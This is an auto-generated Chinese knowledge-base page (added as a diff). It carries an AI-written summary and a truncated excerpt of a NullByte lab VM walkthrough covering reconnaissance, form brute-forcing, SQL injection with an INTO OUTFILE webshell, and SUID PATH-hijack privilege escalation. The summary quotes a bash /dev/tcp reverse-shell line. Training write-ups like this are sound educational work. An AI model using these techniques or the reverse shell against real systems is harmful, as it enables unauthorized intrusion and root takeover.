@@ -1,0 +1,240 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Nullbyte渗透靶场精讲 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>Nullbyte渗透靶场精讲</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-02-07
+ · 作者：l2xcty · <a href="https://xz.aliyun.com/news/91590" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">渗透测试</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：权限提升        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">- 攻击事件背景：本文并非真实攻击事件分析，而是针对 NullByte 渗透测试靶机的全流程实战教学文章，完整演示了从信息收集、Web 渗透、SQL 注入到本地提权获取 root 权限的标准攻击链。其中第四章节“提权”对 Linux SUID 可执行文件提权（PATH 劫持）技术进行了深入讲解与原理剖析，构成文章核心技术内容，与标签库“主机安全-权限提升”直接匹配。
+- 时间线：2026-02-05 01:07 下载 main.gif 并经 exiftool 在 GIF 注释字段发现隐藏字符串 kzMb5nVYJw（隐藏路径）；01:16-01:21 使用 hydra 对 /kzMb5nVYJw/index.php 表单进行字典爆破命中密码 elite；随后确认 420search.php 存在双引号闭合的 union 型 SQL 注入，手动爆库获得 base64 编码的 MD5 密码哈希，john 破解得明文 omega，经 777 端口 SSH 以 ramses 身份登录靶机；通过 SQL INTO OUTFILE 向 /uploads 写入一句话木马与反弹 shell 获得初始 shell 并取得数据库 root 密码 sunnyvale；手动枚举发现 /var/www/backup/procwatch 具有 SUID 权限，利用 PATH 劫持提权获得 root shell 并读取 flag；2026-02-07 文章发布。
+- 攻击原理（权限提升核心机制）：① SUID 特权继承：/var/www/backup/procwatch 设置了 SUID 位，任何用户执行时进程有效用户 ID（EUID）均为 root；② 相对路径调用缺陷：procwatch 内部经 sh 调用 ps 命令时未使用绝对路径，依赖 PATH 环境变量解析；③ PATH 劫持：攻击者执行 export PATH=.:$PATH 将当前目录置于搜索路径最前，使 procwatch 以 root 权限调用攻击者伪造的 ps 程序；④ 两种利用变体：变体一为编译恶意 ps 程序，C 源码中调用 setgid(0)/setuid(0) 将进程有效 UID/GID 强制设为 root，再经 system 启动带 -p 参数的 bash，-p 使 bash 不丢弃 SUID 特权，直接加载 root 环境变量与提示符（root@NullByte#）；变体二为软链接劫持（ln -s /bin/sh ps），使 procwatch 以 root 身份运行系统 /bin/sh（默认指向 dash）；dash 存在防御机制，检测到有效 UID 与实际 UID 不匹配时会立即降权，但因 SUID 父进程的权限切换存在模糊地带，实际仍可获得 root shell（提示符仅显示 #，需 whoami 确认）。
+- 攻击详情：信息收集阶段通过 nmap -sn 探活定位靶机 10.10.10.135，TCP 全端口扫描发现 80（HTTP）、111、777（SSH）、45409（RPC）端口，nmap vuln 脚本与 gobuster 目录扫描发现 /uploads、/phpmyadmin、/javascript 敏感路径；立足点阶段利用 GIF 元数据隐写（exiftool Comment 字段）泄露隐藏路径，hydra 以 http-post-form 模式配合 rockyou.txt 字典爆破表单密码；SQL 注入阶段以双引号闭合构造 union select 逐级爆库（库名/用户/版本→information_schema 表列→users 表数据），并以 INTO OUTFILE 写入一句话木马及反弹 shell（bash -i &gt;&amp; /dev/tcp/10.10.10.136/7777 0&gt;&amp;1）；提权阶段经 sudo -l 确认无 sudo 权限，find / -perm -u=s 枚举 SUID 文件锁定 procwatch，结合 .bash_history 历史命令与运行时进程链（procwatch→sh→ps）确认其以相对路径调用 ps，最终两种 PATH 劫持方式均成功获取 root 权限。
+- 攻击特征：SUID 可执行文件配置不当（root 属主+SUID 且内部以相对路径调用外部命令）是本次提权的根本漏洞；PATH 环境变量劫持无需内核漏洞即可完成本地权限提升；提权前侦察依赖主机侧痕迹（SUID 文件枚举、bash 历史命令、进程行为观察）；bash -p 保留特权与 dash 主动降权的行为差异构成两种利用方式的现象区别，体现对 shell 特权处理机制的深入理解；整体攻击链覆盖侦察→隐写提取→表单爆破→SQL 注入→凭据破解→远程登录→Webshell/反弹 shell→SUID PATH 劫持提权的渗透测试全流程，文章自评难度为入门级，未涉及横向移动、持久化、防御规避等其他主机安全子类内容。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T23:15:15</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">1、信息收集
+一、主机探活：
+利用nmap扫描，发现靶机ip地址10.10.10.135
+┌──(root㉿kali)-[/opt/RedTeam/Nullbyte]
+└─# nmap -sn 10.10.10.0/24
+二、端口扫描
+先利用nmap进行tcp全端口扫描，扫描发现80,111,777,45409这几个端口开放
+┌──(root㉿kali)-[/opt/RedTeam/Nullbyte]
+└─# nmap -sT --min-rate 10000 -p- 10.10.10.135 -oA nmapscan/ports1
+利用默认脚本进一步对端口服务进行探测，80是http，777是ssh，剩下两个是rpc
+┌──(root㉿kali)-[/opt/RedTeam/Nullbyte]
+└─# nmap -sT -sV -sC -p80,111,777,45409 10.10.10.135 -oA nmapscan/detail1
+继续利用nmap进行udp的top20端口进行扫描，没有发现什么有价值的信息
+┌──(root㉿kali)-[/opt/RedTeam/Nullbyte]
+└─# nmap -sU --top-ports 20 10.10.10.135 -oA nmapscan/udp1
+三、漏洞扫描
+在渗透过程中看到dos攻击一般可以忽略，那么剩下的phpmyadmin和uploads需要重点关注
+┌──(root㉿kali)-[/opt/RedTeam/Nullbyte]
+└─# nmap --script=vuln -p80,111,777,45409 10.10.10.135 -oA nmapscan/vuln1
+四、目录扫描：
+这里扫描出了三个路径，/uploads，/phpmyadmin，/javascript，比漏洞扫描多发现一个/javascript
+┌──(root㉿kali)-[/opt/RedTeam/Nullbyte]
+└─# gobuster dir -u http://10.10.10.135/ -w /usr/share/dirbuster/wordlists/directory-list-2.3-medium.txt
+/uploads
+/phpmyadmin
+/javascript
+2、web渗透
+一、找立足点
+访问10.10.10.135
+翻译：“如果你探寻和谐的法则，你将会发现知识”。
+没有多余信息，下载gif
+file分析图片，发现神秘字符串kzMb5nVYJw
+┌──(root㉿kali)-[/opt/RedTeam/Nullbyte]
+└─# wget http://10.10.10.135/main.gif
+--2026-02-05 01:07:24--  http://10.10.10.135/main.gif
+Connecting to 10.10.10.135:80... connected.
+HTTP request sent, awaiting response... 200 OK
+Length: 16647 (16K) [image/gif]
+Saving to: ‘main.gif’
+
+main.gif                                 100%[===============================================================================&gt;]  16.26K  --.-KB/s    in 0s      
+
+2026-02-05 01:07:24 (32.9 MB/s) - ‘main.gif’ saved [16647/16647]
+
+                                                                                                                                                                 
+┌──(root㉿kali)-[/opt/RedTeam/Nullbyte]
+└─# file main.gif
+main.gif: GIF image data, version 89a, 235 x 302
+                                                                                                                                                                 
+┌──(root㉿kali)-[/opt/RedTeam/Nullbyte]
+└─# exiftool main.gif
+ExifTool Version Number         : 13.44
+File Name                       : main.gif
+Directory                       : .
+File Size                       : 17 kB
+File Modification Date/Time     : 2015:08:01 12:39:30-04:00
+File Access Date/Time           : 2026:02:05 01:07:29-05:00
+File Inode Change Date/Time     : 2026:02:05 01:07:24-05:00
+File Permissions                : -rw-rw-r--
+File Type                       : GIF
+File Type Extension             : gif
+MIME Type                       : image/gif
+GIF Version                     : 89a
+Image Width                     : 235
+Image Height                    : 302
+Has Color Map                   : No
+Color Resolution Depth          : 8
+Bits Per Pixel                  : 1
+Background Color                : 0
+Comment                         : P-): kzMb5nVYJw
+Image Size                      : 235x302
+Megapixels                      : 0.071
+在phpmyadmin处尝试字符串作为数据库密码：
+尝试s
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
